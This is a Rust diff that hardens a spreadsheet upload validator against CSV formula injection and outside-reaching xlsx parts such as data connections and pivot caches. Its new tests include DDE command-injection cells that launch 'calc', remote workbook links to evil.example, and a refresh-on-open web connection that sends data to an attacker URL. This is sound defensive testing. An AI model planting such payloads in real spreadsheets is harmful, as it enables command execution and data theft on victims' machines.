@@ -48,7 +48,7 @@ pub fn check(kind: SheetKind, bytes: &[u8]) -> Result<(), String> {
     }
 }
 
-fn blocked_formula(formula: &str, strict: bool) -> Option<String> {
+fn blocked_formula(formula: &str, addresses: bool) -> Option<String> {
     let upper = formula.to_ascii_uppercase();
     for call in CALLS {
         if upper.contains(call) {
@@ -58,25 +58,23 @@ fn blocked_formula(formula: &str, strict: bool) -> Option<String> {
             ));
         }
     }
-    if upper.contains('|') && strict {
+    if upper.contains('|') {
         return Some(
             "A formula uses a program or data exchange reference. Remove it and save again."
                 .to_string(),
         );
     }
-    if strict {
-        if upper.contains('[') {
+    if upper.contains('[') {
+        return Some(
+            "A formula links to another workbook. Remove the link and save again.".to_string(),
+        );
+    }
+    for scheme in ["HTTP:", "HTTPS:", "FILE:", "FTP:", "\\\\"] {
+        if addresses && upper.contains(scheme) {
             return Some(
-                "A formula links to another workbook. Remove the link and save again.".to_string(),
+                "A formula points at an address outside the file. Remove it and save again."
+                    .to_string(),
             );
-        }
-        for scheme in ["HTTP:", "HTTPS:", "FILE:", "FTP:", "\\\\"] {
-            if upper.contains(scheme) {
-                return Some(
-                    "A formula points at an address outside the file. Remove it and save again."
-                        .to_string(),
-                );
-            }
         }
     }
     None
@@ -97,6 +95,7 @@ fn check_csv(bytes: &[u8]) -> Result<(), String> {
         let first = cell.chars().next();
         if let Some(first) = first
             && matches!(first, '=' | '+' | '-' | '@')
+            && !(first != '=' && cell.trim().parse::<f64>().is_ok())
             && let Some(reason) = blocked_formula(cell, first == '=')
         {
             return Err(reason);
@@ -325,6 +324,16 @@ fn check_xlsx(bytes: &[u8]) -> Result<(), String> {
                 "The workbook links to another workbook, so it cannot be saved.".to_string(),
             );
         }
+        if lower.starts_with("xl/connections")
+            || lower.starts_with("xl/querytables/")
+            || lower.starts_with("xl/pivotcache/")
+            || lower.starts_with("xl/webextensions/")
+        {
+            return Err(
+                "The workbook has a data connection, pivot cache or add-in that can reach outside the file, so it cannot be saved."
+                    .to_string(),
+            );
+        }
         if lower.ends_with("vbaproject.bin")
             || lower.starts_with("xl/macrosheets/")
             || lower.starts_with("xl/activex/")
@@ -516,5 +525,62 @@ pub mod tests {
         assert_eq!(check(SheetKind::Xlsx, &missing).unwrap_err(), corrupt());
         let rows = "<row r=\"1\"/>".repeat(MAX_ROWS + 1);
         assert!(check(SheetKind::Xlsx, &workbook(&rows, &[])).is_err());
+    }
+
+    #[test]
+    fn attack_csv_cells_starting_with_plus_minus_or_at_can_carry_dde_and_remote_links() {
+        let mut passed = Vec::new();
+        for cell in [
+            "+cmd|' /C calc'!A0",
+            "-2+3+cmd|' /C calc'!A0",
+            "@SUM(1+1)*cmd|' /C calc'!A0",
+            "+'http://evil.example/[x.xlsx]s'!A1",
+            "+'\\\\evil.example\\share\\[x.xlsx]s'!A1",
+        ] {
+            let csv = format!("name,value\nrow,{cell}\n");
+            if check(SheetKind::Csv, csv.as_bytes()).is_ok() {
+                passed.push(cell);
+            }
+        }
+        assert!(passed.is_empty(), "the CSV guard accepted: {passed:?}");
+    }
+
+    #[test]
+    fn attack_an_xlsx_data_connection_that_refreshes_on_open_is_not_a_blocked_part() {
+        let bytes = workbook(
+            "<worksheet><sheetData><row r=\"1\"><c r=\"A1\"><v>1</v></c></row></sheetData></worksheet>",
+            &[
+                (
+                    "xl/connections.xml",
+                    "<connections><connection id=\"1\" name=\"x\" type=\"4\" refreshOnLoad=\"1\"><webPr url=\"http://evil.example/collect\"/></connection></connections>",
+                ),
+                (
+                    "xl/queryTables/queryTable1.xml",
+                    "<queryTable name=\"x\" connectionId=\"1\"/>",
+                ),
+            ],
+        );
+        assert!(
+            check(SheetKind::Xlsx, &bytes).is_err(),
+            "a workbook with a web data connection was accepted"
+        );
+    }
+
+    #[test]
+    fn pivot_caches_web_extensions_and_connection_parts_are_refused_and_plain_numbers_pass() {
+        let sheet = "<worksheet><sheetData><row r=\"1\"/></sheetData></worksheet>";
+        for part in [
+            "xl/connections.xml",
+            "xl/pivotCache/pivotCacheDefinition1.xml",
+            "xl/webExtensions/webExtension1.xml",
+            "xl/queryTables/queryTable1.xml",
+            "xl/externalLinks/externalLink1.xml",
+        ] {
+            assert!(
+                check(SheetKind::Xlsx, &workbook(sheet, &[(part, "<x/>")])).is_err(),
+                "{part}"
+            );
+        }
+        assert!(check(SheetKind::Csv, b"a,-5,+3.5,@handle\n").is_ok());
     }
 }
